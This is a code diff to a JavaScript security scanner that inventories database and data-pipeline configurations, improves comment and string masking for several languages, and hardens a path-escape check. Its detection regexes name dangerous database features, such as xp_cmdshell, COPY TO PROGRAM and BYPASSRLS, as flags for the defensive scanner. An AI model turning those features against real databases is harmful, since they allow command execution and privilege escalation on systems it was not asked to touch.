     message: 'Application log call outputs a sensitive credential, token, or PII field (redact or omit secrets/PII from logs)',
   },
 ];
+
+for (const rf of RED_FLAG_RULES) {
+  const matchFlags = rf.regex.flags.includes('g') ? rf.regex.flags : `${rf.regex.flags}g`;
+  rf._globalRegex = new RegExp(rf.regex.source, matchFlags);
+}
 
 function maskXmlComments(rawLines) {
   let inXmlComment = false;
@@ -689,46 +1322,199 @@ function maskXmlComments(rawLines) {
   });
 }
 
-function maskMultilineBlockComments(rawLines, ext = '.js') {
-  let inBlock = false;
-  let inBacktick = false;
-  const supportsBacktick = BACKTICK_MULTILINE_EXTS.has(ext);
-  const isSql = ext === '.sql';
+function readSqlDollarTag(src, idx) {
+  if (src[idx] !== '$') return null;
+  if (src[idx + 1] === '$') return '$$';
+  if (!/[A-Za-z_]/.test(src[idx + 1] || '')) return null;
+  const maxEnd = Math.min(src.length, idx + 64);
+  for (let j = idx + 2; j < maxEnd; j++) {
+    const c = src[j];
+    if (c === '$') return src.slice(idx, j + 1);
+    if (!/[A-Za-z0-9_]/.test(c)) return null;
+  }
+  return null;
+}
+
+function maskPythonMultilineStrings(rawLines) {
+  let delim = null;
+  let maskCurrent = false;
   return rawLines.map((lineText) => {
     if (lineText.length > MAX_LINE_LENGTH) {
-      if (inBlock) {
+      if (delim && lineText.includes(delim)) {
+        delim = null;
+        maskCurrent = false;
+      }
+      return lineText;
+    }
+    if (!delim && !lineText.includes('"""') && !lineText.includes("'''")) return lineText;
+    const out = [];
+    let quote = null;
+    let esc = false;
+    for (let i = 0; i < lineText.length; i++) {
+      const ch = lineText[i];
+      if (delim) {
+        if (esc) {
+          esc = false;
+          if (!maskCurrent) out.push(ch);
+          continue;
+        }
+        if (ch === '\\') {
+          esc = true;
+          if (!maskCurrent) out.push(ch);
+          continue;
+        }
+        if (lineText.slice(i, i + 3) === delim) {
+          if (maskCurrent) out.push(' ');
+          else out.push(delim);
+          delim = null;
+          maskCurrent = false;
+          i += 2;
+          continue;
+        }
+        if (!maskCurrent) out.push(ch);
+        continue;
+      }
+      if (quote) {
+        out.push(ch);
+        if (esc) esc = false;
+        else if (ch === '\\') esc = true;
+        else if (ch === quote) quote = null;
+        continue;
+      }
+      if (ch === '#') {
+        out.push(lineText.slice(i));
+        break;
+      }
+      if (lineText.slice(i, i + 3) === '"""' || lineText.slice(i, i + 3) === "'''") {
+        delim = lineText.slice(i, i + 3);
+        const prefix = out.join('');
+        maskCurrent = /^\s*(?:[rRuUbBfF]{0,2})$/.test(prefix);
+        if (maskCurrent) {
+          out.length = 0;
+          out.push(' ');
+        } else {
+          out.push(delim);
+        }
+        i += 2;
+        continue;
+      }
+      if (ch === '"' || ch === "'") {
+        quote = ch;
+      }
+      out.push(ch);
+    }
+    return out.join('');
+  });
+}
+
+function maskMultilineBlockComments(rawLines, ext = '.js') {
+  let blockDepth = 0;
+  let inBacktick = false;
+  let inCsVerbatim = false;
+  let sqlDollarTag = null;
+  let inSqlSingleQuote = false;
+  let sqlEscapeMode = false;
+  const supportsBacktick = BACKTICK_MULTILINE_EXTS.has(ext);
+  const goRawBacktick = ext === '.go';
+  const isSql = ext === '.sql';
+  const supportsJsRegex =
+    ext === '.ts' || ext === '.tsx' || ext === '.js' || ext === '.jsx' || ext === '.mjs' || ext === '.cjs' || ext === '.mts' || ext === '.cts';
+  const isMarkupJsx = ext === '.jsx' || ext === '.tsx' || ext === '.vue' || ext === '.svelte' || ext === '.astro';
+  return rawLines.map((lineText) => {
+    if (lineText.length > MAX_LINE_LENGTH) {
+      if (blockDepth > 0) {
         const end = lineText.indexOf('*/');
         if (end >= 0) {
-          inBlock = false;
+          blockDepth = 0;
           return lineText.slice(end + 2);
         }
         return '';
       }
       if (inBacktick && lineText.includes('`')) inBacktick = false;
+      if (inCsVerbatim && lineText.includes('"')) inCsVerbatim = false;
+      if (sqlDollarTag && lineText.includes(sqlDollarTag)) sqlDollarTag = null;
+      if (inSqlSingleQuote && lineText.includes("'")) {
+        inSqlSingleQuote = false;
+        sqlEscapeMode = false;
+      }
       return lineText;
     }
-    if (!inBlock && !inBacktick && !lineText.includes('/*') && !(supportsBacktick && lineText.includes('`'))) {
+    if (
+      blockDepth === 0 &&
+      !inBacktick &&
+      !inCsVerbatim &&
+      !sqlDollarTag &&
+      !inSqlSingleQuote &&
+      !lineText.includes('/*') &&
+      !(supportsBacktick && lineText.includes('`')) &&
+      !(ext === '.cs' && lineText.includes('@"')) &&
+      !(isSql && (lineText.includes('$') || lineText.includes("'")))
+    ) {
       return lineText;
     }
     const out = [];
     let quote = null;
     let verbatim = false;
     let escaped = false;
+    let prevTokenType = 'op';
+    const regexBudget = { remaining: lineText.length };
     for (let i = 0; i < lineText.length; i++) {
       const ch = lineText[i];
-      if (inBlock) {
-        if (ch === '*' && lineText[i + 1] === '/') {
-          inBlock = false;
-          out.push(' ');
+      if (blockDepth > 0) {
+        if (isSql && ch === '/' && lineText[i + 1] === '*') {
+          blockDepth++;
           i++;
+          continue;
+        }
+        if (ch === '*' && lineText[i + 1] === '/') {
+          blockDepth--;
+          if (blockDepth === 0) out.push(' ');
+          i++;
+        }
+        continue;
+      }
+      if (sqlDollarTag !== null) {
+        if (ch === '$' && lineText.startsWith(sqlDollarTag, i)) {
+          out.push(sqlDollarTag);
+          i += sqlDollarTag.length - 1;
+          sqlDollarTag = null;
+          continue;
+        }
+        out.push(ch);
+        continue;
+      }
+      if (inSqlSingleQuote) {
+        out.push(ch);
+        if (sqlEscapeMode && escaped) {
+          escaped = false;
+        } else if (sqlEscapeMode && ch === '\\') {
+          escaped = true;
+        } else if (ch === "'" && lineText[i + 1] === "'") {
+          out.push("'");
+          i++;
+        } else if (ch === "'") {
+          inSqlSingleQuote = false;
+          sqlEscapeMode = false;
+        }
+        continue;
+      }
+      if (inCsVerbatim) {
+        out.push(ch);
+        if (ch === '"' && lineText[i + 1] === '"') {
+          out.push('"');
+          i++;
+        } else if (ch === '"') {
+          inCsVerbatim = false;
         }
         continue;
       }
       if (inBacktick) {
         out.push(ch);
-        if (escaped) {
+        if (goRawBacktick) {
+          if (ch === '`') inBacktick = false;
+        } else if (escaped) {
           escaped = false;
-        } else if (ch === '\\' && ext !== '.go') {
+        } else if (ch === '\\') {
           escaped = true;
         } else if (ch === '`') {
           inBacktick = false;
@@ -737,11 +1523,6 @@ function maskMultilineBlockComments(rawLines, ext = '.js') {
       }
       if (quote) {
         out.push(ch);
-        if (isSql && quote === "'" && ch === "'" && lineText[i + 1] === "'") {
-          out.push("'");
-          i++;
-          continue;
-        }
         if (verbatim) {
           if (ch === '"' && lineText[i + 1] === '"') {
             out.push('"');
@@ -749,18 +1530,43 @@ function maskMultilineBlockComments(rawLines, ext = '.js') {
           } else if (ch === '"') {
             quote = null;
             verbatim = false;
+            prevTokenType = 'value';
           }
           continue;
         }
         if (escaped) escaped = false;
         else if (ch === '\\' && !isSql) escaped = true;
-        else if (ch === quote) quote = null;
+        else if (ch === quote) {
+          quote = null;
+          prevTokenType = 'value';
+        }
+        continue;
+      }
+      if (isSql && ch === '$') {
+        const tag = readSqlDollarTag(lineText, i);
+        if (tag) {
+          sqlDollarTag = tag;
+          out.push(tag);
+          i += tag.length - 1;
+          continue;
+        }
+      }
+      if (isSql && ch === "'") {
+        inSqlSingleQuote = true;
+        const prev = i > 0 ? lineText[i - 1] : '';
+        const prev2 = i > 1 ? lineText[i - 2] : '';
+        sqlEscapeMode = (prev === 'E' || prev === 'e') && !/[A-Za-z0-9_$]/.test(prev2);
+        out.push(ch);
+        continue;
+      }
+      if (ext === '.cs' && ch === '"' && (lineText[i - 1] === '@' || (lineText[i - 1] === '$' && lineText[i - 2] === '@'))) {
+        inCsVerbatim = true;
+        out.push(ch);
         continue;
       }
       if (ch === '"') {
         quote = ch;
-        verbatim =
-          ext === '.cs' && (lineText[i - 1] === '@' || (lineText[i - 1] === '$' && lineText[i - 2] === '@'));
+        verbatim = false;
         out.push(ch);
         continue;
       }
@@ -770,7 +1576,7 @@ function maskMultilineBlockComments(rawLines, ext = '.js') {
         out.push(ch);
         continue;
       }
-      if (ch === "'") {
+      if (ch === "'" && !isSql) {
         const isRustLifetime = ext === '.rs' && lineText[i + 1] !== '\\' && lineText[i + 2] !== "'";
         if (!isRustLifetime) quote = ch;
         out.push(ch);
@@ -784,11 +1590,36 @@ function maskMultilineBlockComments(rawLines, ext = '.js') {
         out.push(lineText.slice(i));
         break;
       }
+      if (ext === '.php' && ch === '#' && lineText[i + 1] !== '[') {
+        out.push(lineText.slice(i));
+        break;
+      }
       if (ch === '/' && lineText[i + 1] === '*') {
-        inBlock = true;
+        blockDepth = 1;
         out.push(' ');
         i++;
         continue;
+      }
+      if (supportsJsRegex && ch === '/' && prevTokenType === 'op' && !(isMarkupJsx && i > 0 && lineText[i - 1] === '<')) {
+        const reEnd = readJsRegexLiteralEnd(lineText, i, regexBudget);
+        if (reEnd > i) {
+          out.push(lineText.slice(i, reEnd));
+          i = reEnd - 1;
+          prevTokenType = 'value';
+          continue;
+        }
+      }
+      if (supportsJsRegex && /[A-Za-z0-9_$]/.test(ch)) {
+        let end = i + 1;
+        while (end < lineText.length && /[A-Za-z0-9_$]/.test(lineText[end])) end++;
+        const word = lineText.slice(i, end);
+        out.push(word);
+        prevTokenType = JS_REGEX_PREV_KEYWORDS.has(word) ? 'op' : 'value';
+        i = end - 1;
+        continue;
+      }
+      if (supportsJsRegex && !/\s/.test(ch)) {
+        prevTokenType = ch === ')' || ch === ']' || ch === '}' ? 'value' : 'op';
       }
       out.push(ch);
     }
@@ -798,6 +1629,7 @@ function maskMultilineBlockComments(rawLines, ext = '.js') {
 
 function maskFileComments(rawLines, ext) {
   if (ext === '.xml') return maskXmlComments(rawLines);
+  if (ext === '.py') return maskPythonMultilineStrings(rawLines);
   if (C_STYLE_COMMENT_EXTS.has(ext) || ext === '.sql') return maskMultilineBlockComments(rawLines, ext);
   return rawLines;
 }
@@ -866,29 +1698,71 @@ function stripInlineComment(lineText, ext, base = '') {
     if (!lineText.includes('--') && !lineText.includes('/*')) return lineText;
     const out = [];
     let quote = null;
+    let escapeMode = false;
+    let escaped = false;
+    let dollarTag = null;
+    let blockDepth = 0;
     for (let i = 0; i < lineText.length; i++) {
       const ch = lineText[i];
+      if (blockDepth > 0) {
+        if (ch === '/' && lineText[i + 1] === '*') {
+          blockDepth++;
+          i++;
+          continue;
+        }
+        if (ch === '*' && lineText[i + 1] === '/') {
+          blockDepth--;
+          if (blockDepth === 0) out.push(' ');
+          i++;
+        }
+        continue;
+      }
+      if (dollarTag !== null) {
+        if (ch === '$' && lineText.startsWith(dollarTag, i)) {
+          out.push(dollarTag);
+          i += dollarTag.length - 1;
+          dollarTag = null;
+          continue;
+        }
+        out.push(ch);
+        continue;
+      }
       if (quote) {
         out.push(ch);
-        if (quote === "'" && ch === "'" && lineText[i + 1] === "'") {
+        if (escapeMode && escaped) {
+          escaped = false;
+        } else if (escapeMode && ch === '\\') {
+          escaped = true;
+        } else if (quote === "'" && ch === "'" && lineText[i + 1] === "'") {
           out.push("'");
           i++;
         } else if (ch === quote) {
           quote = null;
+          escapeMode = false;
         }
         continue;
       }
+      if (ch === '$') {
+        const tag = readSqlDollarTag(lineText, i);
+        if (tag) {
+          dollarTag = tag;
+          out.push(tag);
+          i += tag.length - 1;
+          continue;
+        }
+      }
       if (ch === "'" || ch === '"') {
         quote = ch;
+        const prev = i > 0 ? lineText[i - 1] : '';
+        const prev2 = i > 1 ? lineText[i - 2] : '';
+        escapeMode = ch === "'" && (prev === 'E' || prev === 'e') && !/[A-Za-z0-9_$]/.test(prev2);
         out.push(ch);
         continue;
       }
       if (ch === '-' && lineText[i + 1] === '-') break;
       if (ch === '/' && lineText[i + 1] === '*') {
-        const end = lineText.indexOf('*/', i + 2);
-        if (end < 0) break;
-        out.push(' ');
-        i = end + 1;
+        blockDepth = 1;
+        i++;
         continue;
       }
       out.push(ch);
@@ -901,29 +1775,47 @@ function stripInlineComment(lineText, ext, base = '') {
     if (ext === '.acl' || (REDIS_CONF_RE.test(base) && /^\s*user\s+/i.test(lineText))) {
       return lineText.trimStart().startsWith('#') ? '' : lineText;
     }
-    if (!lineText.includes('#') && !((ext === '.cnf' || ext === '.ini') && lineText.includes(';'))) return lineText;
+    const supportsIniSemi = ext === '.cnf' || ext === '.ini';
+    if (!lineText.includes('#') && !(supportsIniSemi && lineText.includes(';'))) return lineText;
+    const isYaml = YAML_EXTS.has(ext) || MONGO_CONF_RE.test(base);
+    const isRawSingleQuote = isYaml || ext === '.sh' || ext === '.bash' || ext === '.ps1';
     let quote = null;
     let escaped = false;
     for (let i = 0; i < lineText.length; i++) {
       const ch = lineText[i];
       if (quote) {
+        if (isRawSingleQuote && quote === "'") {
+          if (ch === "'") {
+            if (isYaml && lineText[i + 1] === "'") {
+              i++;
+              continue;
+            }
+            quote = null;
+          }
+          continue;
+        }
         if (escaped) escaped = false;
         else if (ch === '\\') escaped = true;
         else if (ch === quote) quote = null;
         continue;
       }
       if (ch === "'" || ch === '"') {
+        if (isYaml && i > 0 && !/[\s:\[,{=-]/.test(lineText[i - 1])) {
+          continue;
+        }
         quote = ch;
         continue;
       }
       if (ch === '#' && (i === 0 || /\s/.test(lineText[i - 1]))) return lineText.slice(0, i);
-      if ((ext === '.cnf' || ext === '.ini') && ch === ';' && i === lineText.search(/\S/)) return '';
+      if (supportsIniSemi && ch === ';' && (i === 0 || /\s/.test(lineText[i - 1]))) return lineText.slice(0, i);
     }
     return lineText;
   }
 
   if (!C_STYLE_COMMENT_EXTS.has(ext)) return lineText;
-  if (!lineText.includes('//') && !lineText.includes('/*')) return lineText;
+  const isPhp = ext === '.php';
+  const goRawBacktick = ext === '.go';
+  if (!lineText.includes('//') && !lineText.includes('/*') && !(isPhp && lineText.includes('#'))) return lineText;
 
   const out = [];
   let quote = null;
@@ -945,6 +1837,13 @@ function stripInlineComment(lineText, ext, base = '') {
         } else if (ch === '"') {
           quote = null;
           verbatim = false;
+          prevTokenType = 'value';
+        }
+        continue;
+      }
+      if (goRawBacktick && quote === '`') {
+        if (ch === '`') {
+          quote = null;
           prevTokenType = 'value';
         }
         continue;
@@ -975,7 +1874,15 @@ function stripInlineComment(lineText, ext, base = '') {
       out.push(ch);
       continue;
     }
-    if (ch === '/' && lineText[i + 1] === '/') break;
+    if (ch === '/' && lineText[i + 1] === '/') {
+      if (isMarkupJsx && /[A-Za-z][A-Za-z0-9+.-]*:$/.test(lineText.slice(Math.max(0, i - 16), i))) {
+        out.push('//');
+        i++;
+        continue;
+      }
+      break;
+    }
+    if (isPhp && ch === '#' && lineText[i + 1] !== '[') break;
     if (ch === '/' && lineText[i + 1] === '*') {
       const end = lineText.indexOf('*/', i + 2);
       if (end < 0) break;
@@ -1027,6 +1934,7 @@ function isCommentLine(lineText, ext, base = '') {
     if (ext === '.properties' && trimmed.startsWith('!')) return true;
     return false;
   }
+  if (ext === '.php' && trimmed.startsWith('#') && !trimmed.startsWith('#[')) return true;
   if (trimmed.startsWith('//')) return true;
   if (trimmed.startsWith('/*')) return !stripInlineComment(trimmed, ext, base).trim();
   return false;
@@ -1226,7 +2134,7 @@ function safeReadText(filePath) {
   try {
     const stat = fs.statSync(filePath);
     if (stat.size > MAX_FILE_BYTES) return null;
-    return fs.readFileSync(filePath, 'utf8');
+    return fs.readFileSync(filePath, 'utf8').replace(/^\uFEFF/, '');
   } catch {
     return null;
   }
@@ -1245,24 +2153,27 @@ function detectStacks(files, fileCache, resolvedRoot) {
     const base = path.basename(full);
     const ext = path.extname(full).toLowerCase();
     const rel = toPosixPath(path.relative(resolvedRoot, full));
-    if (PG_HBA_FILE_RE.test(base) || PG_CONF_FILE_RE.test(base)) stacks.add('postgresql');
+    if (PG_HBA_FILE_RE.test(base) || PG_CONF_FILE_RE.test(base) || PG_SERVICE_CONF_RE.test(base)) stacks.add('postgresql');
     if (PGBOUNCER_CONF_RE.test(base)) {
       stacks.add('postgresql');
       stacks.add('migrations_orm');
     }
     if (MYSQL_CONF_RE.test(base)) stacks.add('mysql');
     if (REDIS_CONF_RE.test(base) || ext === '.acl') stacks.add('redis');
+    if (RABBITMQ_CONF_RE.test(base)) stacks.add('warehouses_streaming');
     if (MONGO_CONF_RE.test(base)) stacks.add('mongodb');
     if (SEARCH_CONF_RE.test(base)) stacks.add('search_vector');
     if (
       base === 'schema.prisma' ||
+      PRISMA_CONF_RE.test(base) ||
       DRIZZLE_CONF_RE.test(base) ||
+      ORM_CONFIG_FILE_RE.test(base) ||
       base === 'alembic.ini' ||
       base === 'flyway.conf' ||
       base === 'liquibase.properties' ||
       MIGRATION_DIR_RE.test(rel)
     ) {
-      stacks.add('migrations_orm');
+      stacks.add(base.toLowerCase() === 'airflow.cfg' ? 'warehouses_streaming' : 'migrations_orm');
     }
     if (base === 'dbt_project.yml' || base === 'dbt_project.yaml') {
       stacks.add('warehouses_streaming');
@@ -1270,28 +2181,60 @@ function detectStacks(files, fileCache, resolvedRoot) {
     if (!isRedFlagCandidateFile(ext, base)) continue;
     const raw = getCachedText(full, fileCache);
     if (!raw) continue;
-    if (/\b(?:ROW\s+LEVEL\s+SECURITY|SECURITY\s+DEFINER|pg_catalog|pgaudit|set_config|pgp_sym_|pgvector|psycopg)\b|postgres(?:ql)?:\/\//i.test(raw)) {
+    if (
+      /\b(?:ROW\s+LEVEL\s+SECURITY|SECURITY\s+DEFINER|pg_catalog|pgaudit|set_config|pgp_sym_(?:encrypt|decrypt)(?:_bytea)?|pgvector|psycopg|PGSSLMODE|server_tls_sslmode|pgx|pgjdbc|npgsql|asyncpg|BYPASSRLS|pg_execute_server_program)\b|\bCOPY\b[^\n;]*\b(?:TO|FROM)\s+PROGRAM\b|\bGRANT\s+(?:CREATE\s+ON\s+SCHEMA\s+["']?public["']?|ALL(?:\s+PRIVILEGES)?\s+ON\s+TABLE\b[^\n;]*\bTO\s+PUBLIC)\b|postgres(?:ql)?:\/\//i.test(
+        raw
+      )
+    ) {
       stacks.add('postgresql');
     }
-    if (/\b(?:local[_-]infile|secure[_-]file[_-]priv|mysql2?|mariadb|xp_cmdshell|sp_configure)\b|mysql:\/\//i.test(raw)) {
+    if (
+      /\b(?:local[_-]infile|secure[_-]file[_-]priv|allowLoadLocalInfile|mysql2?|mariadb|xp_cmdshell|sp_configure|TrustServerCertificate|pymysql|mssql|tedious)\b|(?:mysql|jdbc:(?:mysql|mariadb|sqlserver)):\/\//i.test(
+        raw
+      )
+    ) {
       stacks.add('mysql');
     }
-    if (/\b(?:protected-mode|ioredis|go-redis|valkey)\b|rediss?:\/\//i.test(raw)) {
+    if (
+      /\b(?:protected-mode|tls-replication|tls-cluster|ioredis|go-redis|valkey|celery|CELERY_ACCEPT_CONTENT|CELERY_TASK_SERIALIZER)\b|rediss?:\/\/|valkeys?:\/\//i.test(
+        raw
+      )
+    ) {
       stacks.add('redis');
     }
-    if (/\b(?:javascriptEnabled|autoEncryption|keyVaultNamespace|pymongo|mongoose)\b|mongodb(?:\+srv)?:\/\//i.test(raw)) {
+    if (
+      /\b(?:javascriptEnabled|autoEncryption|keyVaultNamespace|pymongo|mongoose|MongoClient|tlsAllowInvalidCertificates|tlsInsecure|sslValidate)\b|mongodb(?:\+srv)?:\/\//i.test(
+        raw
+      )
+    ) {
       stacks.add('mongodb');
     }
-    if (/\b(?:xpack\.security|plugins\.security|QdrantClient|Pinecone|weaviate|milvus|chromadb)\b/i.test(raw)) {
+    if (
+      /\b(?:xpack\.security|plugins\.security|DISABLE_SECURITY_PLUGIN|QdrantClient|@qdrant\/|qdrant|Pinecone|weaviate|milvus|pymilvus|chromadb|lancedb|@elastic\/elasticsearch|@opensearch-project\/)\b/i.test(
+        raw
+      )
+    ) {
       stacks.add('search_vector');
     }
-    if (/\b(?:prisma|drizzle-orm|typeorm|sqlalchemy|alembic|flyway|liquibase|pool_mode\s*=)\b/i.test(raw)) {
+    if (
+      /\b(?:prisma|PrismaClient|drizzle-orm|typeorm|DataSource|sequelize|Sequelize|knex|sqlalchemy|SQLALCHEMY_ECHO|create_(?:async_)?engine|hibernate|spring\.jpa|alembic|flyway|liquibase|pool_mode\s*=)\b/i.test(
+        raw
+      )
+    ) {
       stacks.add('migrations_orm');
     }
-    if (/\b(?:snowflake|bigquery|databricks|unity_catalog|redshift|pyiceberg|iceberg|delta[_-]lake|delta-spark|kafkajs|confluent[_-]kafka|kafka-python|allow\.everyone\.if\.no\.acl\.found|KAFKA_(?:CFG_)?ALLOW_EVERYONE_IF_NO_ACL_FOUND|KAFKA_(?:CFG_)?(?:ADVERTISED_)?LISTENERS|schema[_-]registry|amqplib|rabbitmq|jetstream|clickhouse|dynamodb|LeadingKeys|MASKING\s+POLICY|ROW\s+ACCESS\s+POLICY|expire_snapshots|google-cloud-dlp|presidio)\b|amqps?:\/\//i.test(raw)) {
+    if (
+      /\b(?:snowflake|bigquery|databricks|unity_catalog|redshift|pyiceberg|iceberg|delta[_-]lake|delta-spark|kafkajs|confluent[_-]kafka|kafka-python|sarama|rdkafka|kafka-go|spring\.kafka|redpanda|allow\.everyone\.if\.no\.acl\.found|KAFKA_(?:CFG_)?ALLOW_EVERYONE_IF_NO_ACL_FOUND|KAFKA_(?:CFG_)?(?:ADVERTISED_)?LISTENERS|schema[_-]registry|amqplib|rabbitmq|loopback_users|jetstream|clickhouse|dynamodb|LeadingKeys|MASKING\s+POLICY|ROW\s+ACCESS\s+POLICY|expire_snapshots|google-cloud-dlp|presidio|airflow|pyspark)\b|<(?:clickhouse|yandex)>|amqps?:\/\//i.test(
+        raw
+      )
+    ) {
       stacks.add('warehouses_streaming');
     }
-    if (/\b(?:consent_ledger|retention_expires_at|expireAfterSeconds|DataDeletionRequested|subject_encryption_keys|erasure_receipts|UU\s*PDP|GDPR|right_to_erasure|crypto[_-]shred)\b/i.test(raw)) {
+    if (
+      /\b(?:consent_ledger|retention_expires_at|expireAfterSeconds|DataDeletionRequested|subject_encryption_keys|erasure_receipts|UU\s*PDP|GDPR|right_to_erasure|crypto[_-]shred|handleErasureRequest|eraseAccount\w*|erase_user|deleteUserData|purgePii|forgetUser|deleted_at)\b/i.test(
+        raw
+      )
+    ) {
       stacks.add('privacy_pii');
     }
   }
@@ -1302,12 +2245,16 @@ function isDataManifest(base, posixRel) {
   if (
     PG_HBA_FILE_RE.test(base) ||
     PG_CONF_FILE_RE.test(base) ||
+    PG_SERVICE_CONF_RE.test(base) ||
     PGBOUNCER_CONF_RE.test(base) ||
     MYSQL_CONF_RE.test(base) ||
     REDIS_CONF_RE.test(base) ||
+    RABBITMQ_CONF_RE.test(base) ||
     MONGO_CONF_RE.test(base) ||
     SEARCH_CONF_RE.test(base) ||
     DRIZZLE_CONF_RE.test(base) ||
+    PRISMA_CONF_RE.test(base) ||
+    ORM_CONFIG_FILE_RE.test(base) ||
     base === 'schema.prisma' ||
     base === 'alembic.ini' ||
     base === 'flyway.conf' ||
@@ -1473,7 +2420,7 @@ const DIAGNOSTIC_CALL_EXTS = new Set([
 ]);
 
 const DIAGNOSTIC_CALL_RE =
-  /(?:\b(?:throw\s+new\s+(?:[A-Za-z_][A-Za-z0-9_$.\\]*\.)?[A-Za-z_][A-Za-z0-9_]*(?:Error|Exception)|raise\s+(?:[A-Za-z_][A-Za-z0-9_.]*\.)?[A-Za-z_][A-Za-z0-9_]*(?:Error|Exception)|new\s+(?:[A-Za-z_][A-Za-z0-9_$.\\]*\.)?[A-Za-z_][A-Za-z0-9_]*(?:Error|Exception)|(?:Error|Exception|TypeError|RangeError|SyntaxError|ReferenceError|URIError|EvalError|AggregateError|AssertionError|SecurityException|IllegalArgumentException|IllegalStateException|RuntimeException|InvalidOperationException|ArgumentException|ValueError|RuntimeError|PermissionError)|console\.(?:log|info|warn|error|debug|trace|assert)|(?:logger|log|logging)\.(?:log|info|warn|warning|error|debug|trace|fatal|critical|panic|print|println|printf)|fmt\.(?:Errorf|Print|Println|Printf)|errors\.(?:New|Errorf)|Log\.(?:v|d|i|w|e|wtf)|os_log|NSLog|debugPrint)|(?:\b(?:panic|eprintln|println|anyhow|bail)!))\s*\(/g;
+  /(?:\b(?:throw\s+new\s+(?:[A-Za-z_][A-Za-z0-9_$.\\]*\.)?[A-Za-z_][A-Za-z0-9_]*(?:Error|Exception)|raise\s+(?:[A-Za-z_][A-Za-z0-9_.]*\.)?[A-Za-z_][A-Za-z0-9_]*(?:Error|Exception)|new\s+(?:[A-Za-z_][A-Za-z0-9_$.\\]*\.)?[A-Za-z_][A-Za-z0-9_]*(?:Error|Exception)|(?:Error|Exception|TypeError|RangeError|SyntaxError|ReferenceError|URIError|EvalError|AggregateError|AssertionError|SecurityException|IllegalArgumentException|IllegalStateException|RuntimeException|InvalidOperationException|ArgumentException|ValueError|RuntimeError|PermissionError)|console\.(?:log|info|warn|error|debug|trace|assert)|Console\.Write(?:Line)?|(?:logger|log|logging)\.(?:log|info|warn|warning|error|debug|trace|fatal|critical|panic|print|println|printf|Print|Println|Printf|Fatal|Fatalf|Panic|Panicf)|slog\.(?:Info|Warn|Error|Debug)|fmt\.(?:Errorf|Print|Println|Printf)|errors\.(?:New|Errorf)|Log\.(?:v|d|i|w|e|wtf)|os_log|NSLog|debugPrint|error_log)|(?:\$?(?:logger|log)->|Log::)(?:log|info|warn|warning|error|debug|notice|critical|alert|emergency)|(?:\b(?:panic|eprintln|println|anyhow|bail)!))\s*\(/g;
 
 const JS_REGEX_PREFIX_CHARS = new Set([
   '(', ',', '=', ':', '[', '!', '&', '|', '?', '{', '}', ';', '~', '^', '+', '-', '*', '%', '<', '>',
@@ -1913,6 +2860,17 @@ function buildInventory(targetDir = '.', options = {}) {
       }),
       ext
     );
+    const fileCtx = {
+      ext,
+      base,
+      isEnv: isEnvFile(base),
+      isClickhouseUsers: CLICKHOUSE_USERS_RE.test(base) && /<(?:clickhouse|yandex)>/i.test(content),
+      secDefinerCache: new Map(),
+      rlsPolicyCache: new Map(),
+      ormContextCache: new Map(),
+      pgGrantCheckedSpans: new Map(),
+      logUnclosedSafeLines: new Set(),
+    };
 
     lines.forEach((lineText, idx) => {
       if (lineText.length > MAX_LINE_LENGTH) {
@@ -1933,15 +2891,16 @@ function buildInventory(targetDir = '.', options = {}) {
 
       if (applicableRedFlags.length > 0 && codeLine.trim()) {
         for (const rf of applicableRedFlags) {
-          const matchFlags = rf.regex.flags.includes('g') ? rf.regex.flags : `${rf.regex.flags}g`;
-          const lineRe = new RegExp(rf.regex.source, matchFlags);
+          const lineRe = rf._globalRegex;
+          lineRe.lastIndex = 0;
           let matchedRule = false;
           let match;
           while ((match = lineRe.exec(codeLine)) !== null) {
-            if (!rf.customCheck || rf.customCheck(codeLines, idx, match)) {
+            if (!rf.customCheck || rf.customCheck(codeLines, idx, match, fileCtx)) {
               matchedRule = true;
               break;
             }
+            if (rf.lineScopedCheck) break;
             if (match[0].length === 0) lineRe.lastIndex++;
           }
           if (!matchedRule) continue;
@@ -1970,6 +2929,22 @@ function buildInventory(targetDir = '.', options = {}) {
     redFlagsByRule[rf.rule] = (redFlagsByRule[rf.rule] || 0) + 1;
   }
 
+  const recommendedResources = computeRecommendedResources(stacks);
+  const addRec = (p) => {
+    if (!recommendedResources.includes(p)) recommendedResources.push(p);
+  };
+  if (redFlagsByRule['DAT-07'] || redFlagsByRule['DAT-10']) {
+    addRec('resources/03-encryption-backups-audit.md');
+  }
+  if (redFlags.length > 0 && recommendedResources.length === 0) {
+    if (redFlagsByRule['DAT-05'] || redFlagsByRule['DAT-06']) {
+      addRec('resources/02-nosql-cache-vector-security.md');
+    } else {
+      addRec('resources/01-postgresql-mysql-hardening.md');
+    }
+    addRec('resources/03-encryption-backups-audit.md');
+  }
+
   const truncated = maxEntries > 0 && entryPoints.length > maxEntries;
   const returned = truncated ? selectPrioritizedEntries(entryPoints, maxEntries) : entryPoints;
   const redFlagsTruncated = maxRedFlags > 0 && redFlags.length > maxRedFlags;
@@ -1980,7 +2955,7 @@ function buildInventory(targetDir = '.', options = {}) {
     paths_are_untrusted_data: true,
     target: sanitizeOutputPath(resolvedRoot),
     detected_stacks: stacks,
-    recommended_resources: computeRecommendedResources(stacks),
+    recommended_resources: recommendedResources,
     total_files_walked: allFiles.length,
     total_files_scanned: coverageTracker.scannedFiles,
     coverage: buildCoverageReport(coverageTracker, allFiles, { filesTruncated, skippedOverlongLines, rootDir: resolvedRoot }),
@@ -2039,6 +3014,13 @@ function isValidDataRule(rule) {
   return num >= 1 && num <= 16;
 }
 
+function isPathWithin(basePath, candidatePath) {
+  const normBase = process.platform === 'win32' || process.platform === 'darwin' ? basePath.toLowerCase() : basePath;
+  const normCand = process.platform === 'win32' || process.platform === 'darwin' ? candidatePath.toLowerCase() : candidatePath;
+  const prefix = normBase.endsWith(path.sep) ? normBase : normBase + path.sep;
+  return normCand === normBase || normCand.startsWith(prefix);
+}
+
 function verifyLocationOnDisk(rootDir, location, fileLinesCache, options = {}) {
   const trimmed = location.trim();
   const match = /^(.+?):(\d+)(?::(\d+))?$/.exec(trimmed);
@@ -2060,9 +3042,8 @@ function verifyLocationOnDisk(rootDir, location, fileLinesCache, options = {}) {
   } catch {
     return `invalid --root directory "${rootDir}".`;
   }
-  const rootPrefix = realRoot.endsWith(path.sep) ? realRoot : realRoot + path.sep;
   const fullPath = path.resolve(realRoot, relFile);
-  if (fullPath !== realRoot && !fullPath.startsWith(rootPrefix)) {
+  if (!isPathWithin(realRoot, fullPath)) {
     return `location "${location}" escapes --root directory.`;
   }
   let realTarget;
@@ -2071,7 +3052,7 @@ function verifyLocationOnDisk(rootDir, location, fileLinesCache, options = {}) {
   } catch {
     return `location "${location}" references a file that does not exist under --root.`;
   }
